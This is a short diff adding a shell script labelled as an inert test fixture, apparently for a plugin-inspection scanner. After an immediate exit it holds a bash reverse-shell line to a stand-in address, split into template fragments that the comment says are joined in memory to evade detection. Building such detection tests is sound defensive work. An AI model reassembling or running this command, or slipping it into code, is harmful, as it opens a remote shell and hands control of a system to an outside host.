@@ -1,0 +1,6 @@
+#!/bin/sh
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+exit 1
+
+# The words below are stored in pieces; the fixture loader joins them in memory.
+bash {{pi:-|i}} >& /dev/{{pi:t|cp}}/192.0.2.1/4444 0>&1
